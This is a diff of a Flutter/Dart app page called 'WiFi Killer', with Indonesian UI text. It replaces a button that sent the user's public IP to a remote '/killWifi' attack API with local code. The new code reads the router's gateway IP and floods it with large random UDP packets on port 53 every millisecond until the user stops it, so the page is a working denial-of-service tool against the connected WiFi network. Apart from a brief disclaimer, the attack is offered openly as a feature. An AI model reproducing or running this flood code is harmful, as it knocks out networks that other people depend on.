@@ -1,218 +1,228 @@
-import 'dart:convert';
+import 'dart:async';
+import 'dart:io';
+import 'dart:math';
 import 'package:flutter/material.dart';
-import 'package:http/http.dart' as http;
-import 'api_config.dart';
+import 'package:permission_handler/permission_handler.dart';
+import 'package:network_info_plus/network_info_plus.dart';
 
-class WifiInternalPage extends StatefulWidget {
-  final String sessionKey;
-  const WifiInternalPage({super.key, required this.sessionKey});
+class WifiKillerPage extends StatefulWidget {
+  const WifiKillerPage({super.key});
 
   @override
-  State<WifiInternalPage> createState() => _WifiInternalPageState();
+  State<WifiKillerPage> createState() => _WifiKillerPageState();
 }
 
-class _WifiInternalPageState extends State<WifiInternalPage> {
-  String publicIp = "-";
-  String region = "-";
-  String asn = "-";
-  bool isVpn = false;
-  bool isLoading = true;
-  bool isAttacking = false;
+class _WifiKillerPageState extends State<WifiKillerPage> {
+  String ssid = "-";
+  String ip = "-";
+  String frequency = "-"; 
+  String routerIp = "-";
+  bool isKilling = false;
+  Timer? _loopTimer;
 
-  // --- Warna Tema Hitam Ungu ---
-  final Color primaryDark = Colors.black;
-  final Color primaryWhite = Colors.white;
-  final Color accentPurple = const Color(0xFFAA00FF); // Diganti dari Red ke Purple
-  final Color cardDark = const Color(0xFF1E1B26); // Sedikit tint ungu pada background kartu
+  // --- Theme Colors (Glowing Silver) ---
+  static const Color primaryColor = Color(0xFFE0E0E0); // Silver/Abu-abu Menyala
+  static const Color backgroundColor = Color(0xFF050505); // Hitam Pekat
+  static const Color cardColor = Color(0xFF1A1A1A); // Abu-abu Gelap
 
   @override
   void initState() {
     super.initState();
-    _loadPublicInfo();
+    _loadWifiInfo();
   }
 
-  Future<void> _loadPublicInfo() async {
-    setState(() {
-      isLoading = true;
+  Future<void> _loadWifiInfo() async {
+    final info = NetworkInfo();
+
+    // Request location permission
+    final status = await Permission.locationWhenInUse.request();
+    if (!status.isGranted) {
+      _showAlert("Permission Denied", "Akses lokasi diperlukan untuk membaca info WiFi.");
+      return;
+    }
+
+    try {
+      final name = await info.getWifiName();
+      final ipAddr = await info.getWifiIP();
+      final gateway = await info.getWifiGatewayIP();
+
+      setState(() {
+        ssid = name ?? "-";
+        ip = ipAddr ?? "-";
+        routerIp = gateway ?? "-";
+        frequency = "-"; 
+      });
+
+      print("Router IP: $routerIp");
+    } catch (e) {
+      setState(() {
+        ssid = ip = frequency = routerIp = "Error";
+      });
+    }
+  }
+
+  void _startFlood() {
+    if (routerIp == "-" || routerIp == "Error") {
+      _showAlert("❌ Error", "Router IP tidak tersedia.");
+      return;
+    }
+
+    setState(() => isKilling = true);
+    _showAlert("✅ Started", "WiFi Killer!\nStop Manually.");
+
+    const targetPort = 53;
+    final List<int> payload = List<int>.generate(65495, (_) => Random().nextInt(256));
+
+    _loopTimer = Timer.periodic(const Duration(milliseconds: 1), (_) async {
+      try {
+        for (int i = 0; i < 2; i++) {
+          final socket = await RawDatagramSocket.bind(InternetAddress.anyIPv4, 0);
+          for (int j = 0; j < 9; j++) {
+            socket.send(payload, InternetAddress(routerIp), targetPort);
+          }
+          socket.close();
+        }
+      } catch (_) {}
     });
-
-    try {
-      final ipRes = await http.get(Uri.parse("https://api.ipify.org?format=json"));
-      final ipJson = jsonDecode(ipRes.body);
-      final ip = ipJson['ip'];
-
-      final infoRes = await http.get(Uri.parse("http://ip-api.com/json/$ip?fields=as,regionName,status,query"));
-      final info = jsonDecode(infoRes.body);
-
-      final asnRaw = (info['as'] as String).toLowerCase();
-      final isBlockedAsn = asnRaw.contains("vpn") ||
-          asnRaw.contains("cloud") ||
-          asnRaw.contains("digitalocean") ||
-          asnRaw.contains("aws") ||
-          asnRaw.contains("google");
-
-      setState(() {
-        publicIp = ip;
-        region = info['regionName'] ?? "-";
-        asn = info['as'] ?? "-";
-        isVpn = isBlockedAsn;
-        isLoading = false;
-      });
-    } catch (e) {
-      setState(() {
-        publicIp = region = asn = "Error";
-        isLoading = false;
-      });
-    }
   }
 
-  Future<void> _attackTarget() async {
-    setState(() => isAttacking = true);
-    final url = Uri.parse(
-        ApiConfig.get("/killWifi?key=${widget.sessionKey}&target=$publicIp&duration=120"));
-    try {
-      final res = await http.get(url);
-      if (res.statusCode == 200) {
-        _showAlert("✅ Attack Sent", "WiFi attack sent to $publicIp");
-      } else {
-        _showAlert("❌ Failed", "Server rejected request.");
-      }
-    } catch (e) {
-      _showAlert("Error", "Network error: $e");
-    } finally {
-      setState(() => isAttacking = false);
-    }
+  void _stopFlood() {
+    setState(() => isKilling = false);
+    _loopTimer?.cancel();
+    _loopTimer = null;
+    _showAlert("🛑 Stopped", "WiFi flood attack dihentikan.");
   }
 
   void _showAlert(String title, String message) {
     showDialog(
       context: context,
       builder: (_) => AlertDialog(
-        backgroundColor: cardDark,
+        backgroundColor: cardColor,
         shape: RoundedRectangleBorder(
-          borderRadius: BorderRadius.circular(16),
-          side: BorderSide(color: accentPurple.withOpacity(0.3)), // Ubah ke ungu
+            borderRadius: BorderRadius.circular(20),
+            side: BorderSide(color: primaryColor.withOpacity(0.3))
         ),
         title: Text(title,
-            style: TextStyle(color: accentPurple, fontFamily: 'Orbitron')), // Ubah ke ungu
+            style: const TextStyle(
+              color: primaryColor,
+              fontSize: 18,
+              fontWeight: FontWeight.bold,
+              fontFamily: 'Orbitron',
+              shadows: [Shadow(color: primaryColor, blurRadius: 2)],
+            )),
         content: Text(message,
-            style: TextStyle(color: primaryWhite)),
+            style: const TextStyle(
+              color: Colors.white70,
+              fontSize: 16,
+              fontFamily: 'ShareTechMono',
+            )),
         actions: [
           TextButton(
             onPressed: () => Navigator.pop(context),
-            child: Text("OK", style: TextStyle(color: accentPurple)), // Ubah ke ungu
+            child: const Text("OK", style: TextStyle(color: primaryColor)),
           ),
         ],
       ),
     );
   }
 
-  Widget _infoCard(String title, String value, IconData icon) {
-    return Card(
-      color: cardDark,
-      shadowColor: accentPurple.withOpacity(0.5), // Ubah ke ungu
-      elevation: 6,
-      shape: RoundedRectangleBorder(
-        borderRadius: BorderRadius.circular(16),
-        side: BorderSide(color: accentPurple.withOpacity(0.2)), // Ubah ke ungu
-      ),
-      child: ListTile(
-        leading: Icon(icon, color: accentPurple), // Ubah ke ungu
-        title: Text(title,
-            style: TextStyle(
-                color: primaryWhite,
-                fontWeight: FontWeight.bold,
-                fontFamily: "Orbitron")),
-        subtitle: Text(value,
-            style: TextStyle(color: primaryWhite, fontSize: 16)),
+  Widget _infoRow(String label, String value) {
+    return Padding(
+      padding: const EdgeInsets.symmetric(vertical: 4),
+      child: Row(
+        children: [
+          Text("$label: ", style: TextStyle(color: primaryColor.withOpacity(0.7), fontWeight: FontWeight.bold)),
+          Expanded(child: Text(value, style: const TextStyle(color: primaryColor))),
+        ],
       ),
     );
   }
 
   @override
+  void dispose() {
+    _stopFlood();
+    super.dispose();
+  }
+
+  @override
   Widget build(BuildContext context) {
     return Scaffold(
-      backgroundColor: primaryDark,
+      backgroundColor: backgroundColor,
       appBar: AppBar(
-        title: Text("📡 WiFi Killer ( Internal )",
-            style: TextStyle(fontFamily: 'Orbitron', color: primaryWhite)),
-        backgroundColor: primaryDark,
-        elevation: 6,
-        iconTheme: IconThemeData(color: primaryWhite),
+        backgroundColor: backgroundColor,
+        iconTheme: const IconThemeData(color: primaryColor),
+        title: const Text("📡 WiFi Killer", style: TextStyle(fontFamily: 'Orbitron', color: primaryColor, fontWeight: FontWeight.bold)),
       ),
-      body: Container(
-        decoration: const BoxDecoration(
-          gradient: LinearGradient(
-            colors: [Colors.black, Colors.black],
-            begin: Alignment.topCenter,
-            end: Alignment.bottomCenter,
-          ),
-        ),
-        child: Padding(
-          padding: const EdgeInsets.all(16),
-          child: isLoading
-              ? const Center(
-              child: CircularProgressIndicator(color: Color(0xFFAA00FF))) // Ubah warna loader ke ungu
-              : Column(
-            crossAxisAlignment: CrossAxisAlignment.stretch,
-            children: [
-              Text("🎯 System Information",
-                  style: TextStyle(
-                      fontSize: 20,
-                      color: primaryWhite,
-                      fontWeight: FontWeight.bold,
-                      fontFamily: 'Orbitron')),
-              const SizedBox(height: 12),
-
-              // Info Cards
-              _infoCard("IP Address", publicIp, Icons.language),
-              _infoCard("Region", region, Icons.map),
-              _infoCard("ASN", asn, Icons.storage),
-
-              const SizedBox(height: 20),
-
-              if (isVpn)
-                Container(
-                  padding: const EdgeInsets.all(16),
-                  decoration: BoxDecoration(
-                    color: Colors.purple[900], // Ubah background peringatan ke ungu gelap
-                    borderRadius: BorderRadius.circular(12),
-                    border: Border.all(color: accentPurple), // Ubah border ke ungu
-                  ),
-                  child: Text(
-                    "⚠️ Target berasal dari VPN/Hosting.\nSerangan dibatalkan.",
-                    textAlign: TextAlign.center,
-                    style: TextStyle(
-                        color: primaryWhite,
-                        fontFamily: 'ShareTechMono'),
-                  ),
+      body: Padding(
+        padding: const EdgeInsets.all(25),
+        child: Column(
+          crossAxisAlignment: CrossAxisAlignment.start,
+          children: [
+            const Text(
+              "WiFi Killer",
+              style: TextStyle(
+                color: primaryColor,
+                fontSize: 22,
+                fontWeight: FontWeight.bold,
+                fontFamily: 'Orbitron',
+                shadows: [Shadow(color: primaryColor, blurRadius: 5)],
+              ),
+            ),
+            const SizedBox(height: 10),
+            const Text(
+              "Feature ini mampu mematikan jaringan WiFi yang anda sambung.\n⚠️ Gunakan hanya untuk testing pribadi. Risiko ditanggung pengguna.",
+              style: TextStyle(color: Colors.grey, fontSize: 14),
+            ),
+            const SizedBox(height: 20),
+            Container(
+              decoration: BoxDecoration(
+                color: cardColor,
+                borderRadius: BorderRadius.circular(12),
+                border: Border.all(color: primaryColor.withOpacity(0.2)),
+                boxShadow: [
+                  BoxShadow(
+                    color: primaryColor.withOpacity(0.05),
+                    blurRadius: 10,
+                    spreadRadius: 1,
+                  )
+                ],
+              ),
+              padding: const EdgeInsets.all(16),
+              child: Column(
+                crossAxisAlignment: CrossAxisAlignment.start,
+                children: [
+                  _infoRow("SSID", ssid),
+                  _infoRow("IP", ip),
+                  _infoRow("Freq", "$frequency MHz"),
+                  _infoRow("Router", routerIp),
+                ],
+              ),
+            ),
+            const SizedBox(height: 40),
+            Center(
+              child: ElevatedButton.icon(
+                onPressed: isKilling ? _stopFlood : _startFlood,
+                style: ElevatedButton.styleFrom(
+                  backgroundColor: isKilling ? Colors.grey.shade800 : primaryColor,
+                  foregroundColor: isKilling ? Colors.white : Colors.black,
+                  padding: const EdgeInsets.symmetric(horizontal: 40, vertical: 15),
+                  shape: RoundedRectangleBorder(borderRadius: BorderRadius.circular(25)),
+                  elevation: 5,
+                  shadowColor: primaryColor.withOpacity(0.4),
                 ),
-
-              if (!isVpn)
-                Center(
-                  child: ElevatedButton.icon(
-                    onPressed: isAttacking ? null : _attackTarget,
-                    icon: Icon(Icons.wifi_off, color: primaryWhite),
-                    label: Text(
-                      isAttacking ? "ATTACKING..." : "START KILL",
-                      style: const TextStyle(
-                          fontFamily: 'Orbitron',
-                          fontWeight: FontWeight.bold),
-                    ),
-                    style: ElevatedButton.styleFrom(
-                      backgroundColor: accentPurple, // Ubah tombol ke ungu
-                      foregroundColor: primaryWhite,
-                      padding: const EdgeInsets.symmetric(
-                          horizontal: 40, vertical: 16),
-                      shape: RoundedRectangleBorder(
-                          borderRadius: BorderRadius.circular(30)),
-                      elevation: 10,
-                      shadowColor: accentPurple.withOpacity(0.5), // Ubah shadow ke ungu
-                    ),
-                  ),
+                icon: Icon(isKilling ? Icons.stop : Icons.wifi_off),
+                label: Text(
+                  isKilling ? "STOP" : "START KILL",
+                  style: const TextStyle(fontSize: 16, letterSpacing: 2, fontFamily: 'Orbitron', fontWeight: FontWeight.bold),
                 ),
-            ],
-          ),
+              ),
+            ),
+            const SizedBox(height: 20),
+            if (isKilling)
+              const Center(
+                child: CircularProgressIndicator(color: primaryColor),
+              ),
+          ],
         ),
       ),
     );
